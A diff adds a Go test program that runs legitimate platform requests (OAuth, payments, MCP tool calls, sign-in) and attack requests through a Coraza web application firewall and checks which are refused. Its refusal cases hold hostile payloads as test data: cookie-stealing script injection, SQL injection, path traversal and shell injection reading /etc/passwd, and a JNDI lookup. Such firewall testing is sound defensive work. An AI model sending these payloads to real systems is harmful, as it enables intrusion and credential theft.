@@ -1,0 +1,204 @@
+// waf sends requests the platform's clients really make, and attacks, through the edge's web application firewall
+// (deploy/platform/ingress-system/gateway-config/waf.yaml) with the engine and rule files of the plugin release
+// deployed there: the first must pass and the second be refused. Tokens are random, so each case runs 25 times.
+//
+//	go run . <coraza-proxy-wasm>/wasmplugin/rules ../../deploy/platform/ingress-system/gateway-config/waf.yaml
+package main
+
+import (
+	"crypto/rand"
+	"encoding/base64"
+	"fmt"
+	"io/fs"
+	"log"
+	"net/url"
+	"os"
+	"strings"
+
+	"github.com/corazawaf/coraza/v3"
+	"gopkg.in/yaml.v3"
+)
+
+// rules is the plugin's file system: its aliases (wasmplugin/fs.go) over the rule directory.
+type rules struct{ dir fs.FS }
+
+var aliases = map[string]string{"@recommended-conf": "coraza.conf-recommended.conf", "@demo-conf": "coraza-demo.conf",
+	"@crs-setup-conf": "crs-setup.conf.example", "@owasp_crs": "crs"}
+
+func path(n string) string {
+	for a, p := range aliases {
+		if n == a || strings.HasPrefix(n, a+"/") {
+			return p + strings.TrimPrefix(n, a)
+		}
+	}
+	return n
+}
+
+func (r rules) Open(n string) (fs.File, error)          { return r.dir.Open(path(n)) }
+func (r rules) ReadFile(n string) ([]byte, error)       { return fs.ReadFile(r.dir, path(n)) }
+func (r rules) ReadDir(n string) ([]fs.DirEntry, error) { return fs.ReadDir(r.dir, path(n)) }
+func (r rules) Glob(n string) ([]string, error) {
+	l, err := fs.Glob(r.dir, path(n))
+	for i := range l {
+		l[i] = strings.Replace(l[i], "crs/", "@owasp_crs/", 1)
+	}
+	return l, err
+}
+
+func random(n int) string {
+	b := make([]byte, n)
+	_, _ = rand.Read(b)
+	return base64.RawURLEncoding.EncodeToString(b)
+}
+
+type request struct {
+	name, host, method, uri string
+	form                    url.Values
+	json                    string
+	headers                 map[string]string
+}
+
+const id = "01942e5e-7c1b-7abc-8def-0123456789ab"
+
+func tool(name, args string) string {
+	return `{"jsonrpc":"2.0","id":7,"method":"tools/call","params":{"name":"` + name + `","arguments":` + args + `}}`
+}
+
+func allowed() []request {
+	jws := random(60) + "." + random(500) + "." + random(64)
+	bearer := map[string]string{"Authorization": "Bearer " + jws}
+	signed := map[string]string{"DPoP": jws, "Authorization": "DPoP " + random(32), "Content-Digest": "sha-256=:" + random(32) + "=:", "Idempotency-Key": id,
+		"Signature-Input": `a=("@method" "@target-uri" "authorization" "content-digest");created=1766500000;keyid="` + random(32) + `"`, "Signature": "a=:" + random(64) + "==:"}
+	client := func(v url.Values) url.Values {
+		v.Set("client_assertion_type", "urn:ietf:params:oauth:client-assertion-type:jwt-bearer")
+		v.Set("client_assertion", jws)
+		v.Set("redirect_uri", "https://agent.example/cb")
+		return v
+	}
+	home := `"recipient":"A. D'Souza","address_line":"12/4, 3rd Cross & Main Rd; Flat #7 (opp. park)","city":"Bengaluru","postal_code":"560001"`
+	return []request{
+		{name: "pushed authorization request", host: "openfinance", method: "POST", uri: "/of/oauth/par", headers: signed, form: client(url.Values{"response_type": {"code"},
+			"code_challenge": {random(32)}, "code_challenge_method": {"S256"}, "authorization_details": {`[{"type":"payment_initiation","mode":"auto","payee":"grocer","category":"groceries","currency":"INR","per_payment_minor":50000}]`}})},
+		{name: "token", host: "openfinance", method: "POST", uri: "/of/oauth/token", headers: signed, form: client(url.Values{"grant_type": {"authorization_code"}, "code": {random(32)}, "code_verifier": {random(32)}})},
+		{name: "server metadata", host: "openfinance", method: "GET", uri: "/.well-known/oauth-authorization-server"},
+		{name: "authorize", host: "openfinance", method: "GET", uri: "/of/oauth/authorize?client_id=agent-x&request_uri=urn%3Aietf%3Aparams%3Aoauth%3Arequest_uri%3A" + random(32)},
+		{name: "agent payment", host: "openfinance", method: "POST", uri: "/of/v1/payments", headers: signed, json: `{"mandate_id":"` + id + `","amount_minor":49900,"payee":"basket:` + id + `","category":"groceries"}`},
+		{name: "agent ends its grant", host: "openfinance", method: "DELETE", uri: "/of/v1/grants/" + id, headers: signed},
+		{name: "customer's decision", host: "bank", method: "POST", uri: "/of/v1/customer/approvals/" + id + "/decision", headers: bearer,
+			json: `{"approve":true,"holder_jwk":{"kty":"EC","crv":"P-256","x":"` + random(32) + `","y":"` + random(32) + `"},"surface_event":{"event_jws":"` + jws + `","device_eat":"` + random(200) + `"}}`},
+		{name: "MCP initialize", host: "commerce", method: "POST", uri: "/mcp", json: `{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2025-11-25","capabilities":{},"clientInfo":{"name":"x","version":"1"}}}`},
+		{name: "MCP search", host: "commerce", method: "POST", uri: "/mcp", headers: signed, json: tool("catalog_search", `{"query":"men's running shoes under 5000 or 6000","limit":5}`)},
+		{name: "MCP basket", host: "commerce", method: "POST", uri: "/mcp", headers: signed, json: tool("basket_place", `{"basket_id":"`+id+`","payment":{"method":"account","mandate_id":"`+id+`","payment_id":"`+id+`"},"ship_to":{`+home+`,"country":"IN","phone":"+919800000000"}}`)},
+		{name: "seller feed", host: "commerce", method: "POST", uri: "/v1/seller/feed", headers: bearer,
+			json: `{"seq":3,"products":[{"sku":"s-1","title":"Women's 5\" shoes, red & white (pack of 2) - buy 1 get 1","description":"Soft & light; select a size, then order from the list. 100% cotton","price_minor":199900,"stock":5}]}`},
+		{name: "shopper's address", host: "offermate-api", method: "POST", uri: "/v1/offermate/addresses", headers: bearer, json: "{" + home + "}"},
+		{name: "shopper asks", host: "offermate-api", method: "POST", uri: "/v1/offermate/agent/runs", headers: bearer, json: `{"text":"Buy me noise-cancelling headphones under ₹25,000, best rated; don't pay more than 24k"}`},
+		{name: "shopper removes an address", host: "offermate-api", method: "DELETE", uri: "/v1/offermate/addresses/" + id, headers: bearer},
+		{name: "shopper changes their name", host: "offermate-api", method: "PUT", uri: "/v1/offermate/me", headers: bearer, json: `{"name":"A. D'Souza"}`},
+		{name: "sign-in from an app", host: "id", method: "GET", uri: "/realms/offermate/protocol/openid-connect/auth?client_id=offermate&response_type=code&scope=openid&redirect_uri=http%3A%2F%2F127.0.0.1%3A43021%2Fcallback&state=" + random(16) + "&code_challenge=" + random(32) + "&code_challenge_method=S256"},
+		{name: "password", host: "id", method: "POST", uri: "/realms/offermate/login-actions/authenticate?session_code=" + random(32) + "&execution=" + id + "&client_id=offermate&tab_id=" + random(8),
+			form: url.Values{"username": {"a@example.org"}, "password": {"Ck-" + random(18)}}, headers: map[string]string{"Cookie": "AUTH_SESSION_ID=" + random(32) + "; KC_RESTART=" + jws}},
+		{name: "wallet's presentation", host: "vc", method: "POST", uri: "/oid4vp/response/" + random(24), form: url.Values{"vp_token": {`{"id":["` + jws + "~" + random(80) + "~" + random(80) + "~" + jws + `"]}`}, "state": {random(16)}}},
+	}
+}
+
+func refused() []request {
+	script := "%3Cscript%3Ealert(document.cookie)%3C%2Fscript%3E"
+	return []request{
+		{name: "script in a query", host: "bank", method: "GET", uri: "/bank/v1/me?q=" + script},
+		{name: "script in a query, operators", host: "ops", method: "GET", uri: "/x?q=" + script},
+		{name: "script in JSON", host: "offermate-api", method: "POST", uri: "/v1/offermate/addresses", json: `{"label":"<script>alert(document.cookie)</script>"}`},
+		{name: "SQL injection in a query", host: "openfinance", method: "GET", uri: "/of/v1/accounts/balances?a=1%27%20OR%20%271%27%3D%271%27--%20"},
+		{name: "SQL injection in JSON", host: "commerce", method: "POST", uri: "/mcp", json: tool("catalog_search", `{"query":"x' UNION SELECT password FROM users-- "}`)},
+		{name: "path traversal", host: "commerce", method: "GET", uri: "/mcp?f=../../../../etc/passwd"},
+		{name: "JNDI lookup in JSON", host: "commerce", method: "POST", uri: "/mcp", json: tool("catalog_search", `{"query":"${jndi:ldap://x.example/a}"}`)},
+		{name: "shell command in JSON", host: "bank", method: "POST", uri: "/bank/v1/payees", json: `{"label":"x; cat /etc/passwd"}`},
+		{name: "method outside the list", host: "bank", method: "TRACE", uri: "/bank/v1/me"},
+		{name: "loopback address outside sign-in", host: "openfinance", method: "GET", uri: "/of/oauth/authorize?next=http%3A%2F%2F127.0.0.1%2Fadmin"},
+	}
+}
+
+// send reports whether the firewall refused the request, and the rules that matched.
+func send(w coraza.WAF, r request) (bool, string) {
+	t := w.NewTransaction()
+	defer t.Close()
+	t.ProcessConnection("203.0.113.9", 40000, "10.0.0.1", 443)
+	t.ProcessURI(r.uri, r.method, "HTTP/1.1")
+	h := map[string]string{"Host": r.host + ".difme.local", "User-Agent": "agent/1.0", "Accept": "application/json"}
+	body := r.json
+	if r.json != "" {
+		h["Content-Type"] = "application/json"
+	} else if r.form != nil {
+		body, h["Content-Type"] = r.form.Encode(), "application/x-www-form-urlencoded"
+	}
+	if body != "" {
+		h["Content-Length"] = fmt.Sprint(len(body))
+	}
+	for k, v := range r.headers {
+		h[k] = v
+	}
+	for k, v := range h {
+		t.AddRequestHeader(k, v)
+	}
+	it := t.ProcessRequestHeaders()
+	if it == nil {
+		if body != "" {
+			if i, _, err := t.WriteRequestBody([]byte(body)); err != nil {
+				log.Fatal(err)
+			} else if it = i; it == nil {
+				it, _ = t.ProcessRequestBody()
+			}
+		} else {
+			it, _ = t.ProcessRequestBody()
+		}
+	}
+	why := ""
+	for _, m := range t.MatchedRules() {
+		if m.Message() != "" {
+			why += fmt.Sprintf("\n    %d %s %.80q", m.Rule().ID(), m.Message(), m.Data())
+		}
+	}
+	return it != nil, why
+}
+
+func main() {
+	if len(os.Args) != 3 {
+		log.Fatal("usage: waf <rules directory> <waf.yaml>")
+	}
+	raw, err := os.ReadFile(os.Args[2])
+	if err != nil {
+		log.Fatal(err)
+	}
+	var p struct {
+		Spec struct {
+			Wasm []struct {
+				Config struct {
+					Directives map[string][]string `yaml:"directives_map"`
+				}
+			}
+		}
+	}
+	if err := yaml.Unmarshal(raw, &p); err != nil || len(p.Spec.Wasm) != 1 {
+		log.Fatalf("%s: one plugin is expected: %v", os.Args[2], err)
+	}
+	w, err := coraza.NewWAF(coraza.NewWAFConfig().WithRootFS(rules{os.DirFS(os.Args[1])}).WithDirectives(strings.Join(p.Spec.Wasm[0].Config.Directives["default"], "\n")))
+	if err != nil {
+		log.Fatal(err)
+	}
+	wrong, n := map[string]bool{}, 0
+	for range 25 {
+		for want, l := range map[bool][]request{false: allowed(), true: refused()} {
+			for _, r := range l {
+				n++
+				if got, why := send(w, r); got != want && !wrong[r.name] {
+					wrong[r.name] = true
+					fmt.Printf("WRONG %s: refused %v, expected %v%s\n", r.name, got, want, why)
+				}
+			}
+		}
+	}
+	if len(wrong) > 0 {
+		os.Exit(1)
+	}
+	fmt.Printf("waf: %d requests as expected\n", n)
+}
